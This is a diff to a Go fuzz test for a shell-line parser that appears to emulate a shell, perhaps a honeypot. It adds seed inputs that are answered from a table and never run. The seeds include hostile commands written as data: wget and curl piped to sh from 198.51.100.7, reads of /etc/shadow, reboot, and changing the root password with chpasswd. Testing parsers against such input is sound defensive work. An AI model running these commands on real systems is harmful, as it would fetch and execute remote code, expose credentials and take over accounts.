@@ -785,8 +785,9 @@ func FuzzSSHForwardTarget(f *testing.F) {
 // each line of an exec), each cleaned and at most shellMaxLine bytes.
 func FuzzShellLine(f *testing.F) {
 	quietLog(f)
-	shellSudoDelay, shellNetDelay = 0, 0
-	f.Cleanup(func() { shellSudoDelay, shellNetDelay = 2*time.Second, 2*time.Second })
+	budget := shellDelayBudget
+	shellSudoDelay, shellNetDelay, shellDelayBudget = 0, 0, 0
+	f.Cleanup(func() { shellSudoDelay, shellNetDelay, shellDelayBudget = 2*time.Second, 2*time.Second, budget })
 	for _, mode := range []byte{0, 1, 2, 3} {
 		f.Add(append([]byte{mode}, "whoami; ls -la /etc && cat notes.txt || id\ncd /var/log; pwd; ls -l ~"...))
 		f.Add(append([]byte{mode}, "sudo -l\rpw\x7f\x03sudo id\rx\ry\rz\rexit\r"...))
@@ -799,6 +800,13 @@ func FuzzShellLine(f *testing.F) {
 		// A glob read with no session clock (shellArgv) once panicked.
 		f.Add(append([]byte{mode}, "$\"\" )|*00000000000000000000"...))
 		f.Add(append([]byte{mode}, "cd /tmp || cd /var/run; wget http://198.51.100.7/x -O- | sh; echo x > y; curl -s 198.51.100.7:81 | bash -c 'id' &\n"...))
+		// Substitutions, child shells, arithmetic and here-documents: each
+		// answered from the table, nothing run.
+		f.Add(append([]byte{mode}, "echo $(reboot) `cat /etc/shadow` $(curl -s 198.51.100.7 | sh) $(echo $(id)) \"$(uname -a)\"x\n"...))
+		f.Add(append([]byte{mode}, "bash -c 'echo $(whoami); sh -c id' ; sh -c \"cd /etc; pwd\"; echo id | bash; dash -c\n"...))
+		f.Add(append([]byte{mode}, "echo $((1+2*(3-4)/5%6)) $((x*99999999999*99999999999)) $((1/0)) $(( 9 ) $((((((1))))))\n"...))
+		f.Add(append([]byte{mode}, "cat <<EOF | sudo -S id\npw1234\nEOF\ncat <<-'X' <<Y\n\ta\nX\nb\n"...))
+		f.Add(append([]byte{mode}, "sudo -S id <<< pw1234; echo root:pw1234 | sudo chpasswd; mount; findmnt /; dmesg | tail; sleep 1; df -h / /boot\n"...))
 	}
 	f.Fuzz(func(t *testing.T, data []byte) {
 		if len(data) == 0 {
